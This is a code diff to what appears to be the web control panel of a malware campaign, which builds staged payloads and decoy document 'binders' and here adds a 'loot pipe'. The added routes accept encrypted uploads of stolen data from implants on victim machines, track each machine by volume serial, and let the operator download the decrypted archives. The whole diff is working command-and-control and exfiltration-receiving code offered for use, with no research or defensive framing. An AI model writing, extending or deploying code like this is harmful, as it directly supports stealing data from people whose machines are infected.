@@ -15,7 +15,9 @@ Pages:
 
 import functools
 import glob
+import hashlib
 import hmac
+import io
 import os
 import re
 import secrets
@@ -32,13 +34,20 @@ from flask import (Flask, Response, abort, redirect, render_template,
 ROOT = Path(os.environ.get("RBH_ROOT", "/opt/rbh-builder"))
 CONF = ROOT / "config" / "campaign.conf"
 PAYLOAD = Path("/srv/payload")
+LOOT = Path("/srv/payload/loot")
 LOG = ROOT / "logs" / "last-rotate.log"
 ROTATE = ROOT / "tools" / "rotate.sh"
 BUILD_BINDER = ROOT / "tools" / "build_binder.sh"
 DECOYS = ROOT / "decoys"
 PATTERN = re.compile(r"^rbh-[0-9]{8}-[0-9]{4}$")
-FILES = {"stage1.bin", "stage2.bin", "host.exe", "payload.dll", "stager.exe", "manifest.txt"}
+LOOT_BUILD_RE = re.compile(r"^rbh-[0-9]{8}-[0-9]{4}$")
+LOOT_SERIAL_RE = re.compile(r"^[0-9A-Fa-f]{8}$")
+LOOT_STAMP_RE = re.compile(r"^[0-9]{8}_[0-9]{6}$")
+FILES = {"stage1.bin", "stage2.bin", "host.exe", "payload.dll", "stager.exe", "manifest.txt", "collector.exe"}
 BINDER_TYPES = {"pdf", "docx", "xlsx", "pptx", "png", "scr"}
+LOOT_MAGIC = b"LOOT01"
+LOOT_NONCE_LEN = 12
+LOOT_TAG_LEN = 16
 
 app = Flask(__name__)
 app.secret_key = (ROOT / "panel" / "secret.key").read_bytes().strip()
@@ -305,10 +314,122 @@ def settings():
     return redirect(url_for("dashboard"))
 
 
+# --- loot pipe ---------------------------------------------------------------
+
+def _loot_key_ok() -> bool:
+    """The chain's own key gate, re-checked at the panel boundary. Nginx has
+    already rejected the wrong key — this is the second lock on the door."""
+    given = request.headers.get("X-RBH-Key", "")
+    expected = conf().get("KEY", "")
+    if not expected:
+        return False
+    return hmac.compare_digest(expected.encode(), given.encode())
+
+
+def _loot_gcm_key() -> bytes:
+    """Same derivation as the implant: AES-256 key = SHA-256(campaign key)."""
+    return hashlib.sha256(conf().get("KEY", "").encode()).digest()
+
+
+def _loot_decrypt(blob: bytes) -> bytes:
+    """LOOT01 blob -> plaintext zip. Shape-checked before any crypto runs."""
+    if len(blob) < len(LOOT_MAGIC) + LOOT_NONCE_LEN + LOOT_TAG_LEN:
+        abort(400)
+    if blob[:len(LOOT_MAGIC)] != LOOT_MAGIC:
+        abort(400)
+    nonce = blob[len(LOOT_MAGIC):len(LOOT_MAGIC) + LOOT_NONCE_LEN]
+    ct = blob[len(LOOT_MAGIC) + LOOT_NONCE_LEN:]
+    try:
+        from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+        return AESGCM(_loot_gcm_key()).decrypt(nonce, ct, None)
+    except Exception:
+        abort(400)
+
+
+def loot_machines() -> list:
+    """One entry per machine (volserial dir): blob count, sizes, last seen."""
+    out = []
+    try:
+        for d in sorted(Path(LOOT).iterdir()):
+            if not d.is_dir():
+                continue
+            builds = []
+            total = 0
+            count = 0
+            newest = 0
+            try:
+                for bd in sorted(d.iterdir()):
+                    if not bd.is_dir():
+                        continue
+                    blobs = [(f.name, f.stat().st_size, f.stat().st_mtime)
+                             for f in bd.iterdir() if f.is_file() and f.suffix == ".loot"]
+                    if blobs:
+                        builds.append({"build": bd.name, "blobs": blobs,
+                                       "size": sum(s for _, s, _ in blobs)})
+                        count += len(blobs)
+                        total += sum(s for _, s, _ in blobs)
+                        newest = max(newest, max(m for _, _, m in blobs))
+            except OSError:
+                continue
+            if count:
+                out.append({"serial": d.name, "count": count, "total": total,
+                            "newest": newest,
+                            "when": time.strftime("%Y-%m-%d %H:%M UTC", time.gmtime(newest)),
+                            "builds": builds})
+    except OSError:
+        pass
+    return out
+
+
+@app.route("/loot/<build>/<serial>/<stamp>", methods=["POST"])
+def loot_upload(build, serial, stamp):
+    """Chain-side upload. Nginx key-gated; re-verified here. Atomic write."""
+    if not _loot_key_ok():
+        abort(403)
+    if not (PATTERN.fullmatch(build) and LOOT_SERIAL_RE.fullmatch(serial)
+            and LOOT_STAMP_RE.fullmatch(stamp)):
+        abort(400)
+    data = request.get_data()
+    if not data or len(data) > 64 * 1024 * 1024:
+        abort(400)
+    d = LOOT / build / serial
+    try:
+        d.mkdir(parents=True, exist_ok=True)
+        target = d / f"{stamp}.loot"
+        tmp = d / f"{stamp}.{os.getpid()}.part"
+        tmp.write_bytes(data)
+        os.replace(tmp, target)
+    except OSError:
+        abort(500)
+    return "", 201
+
+
 @app.route("/loot")
 @login_required
 def loot():
-    return render_template("loot.html")
+    return render_template("loot.html", machines=loot_machines())
+
+
+@app.route("/loot/download/<build>/<serial>/<stamp>")
+@login_required
+def loot_download(build, serial, stamp):
+    """Operator download: decrypt-on-request, ciphertext never leaves here
+    unencrypted at rest. Auth is the panel login — the browser has no key."""
+    if not (PATTERN.fullmatch(build) and LOOT_SERIAL_RE.fullmatch(serial)
+            and LOOT_STAMP_RE.fullmatch(stamp)):
+        abort(400)
+    path = LOOT / build / serial / f"{stamp}.loot"
+    try:
+        if not path.is_file():
+            abort(404)
+        blob = path.read_bytes()
+    except OSError:
+        abort(404)
+    plain = _loot_decrypt(blob)
+    resp = send_file(io.BytesIO(plain), as_attachment=True,
+                     download_name=f"loot_{serial}_{stamp}.zip",
+                     mimetype="application/zip")
+    return resp
 
 
 # --- binders -----------------------------------------------------------------
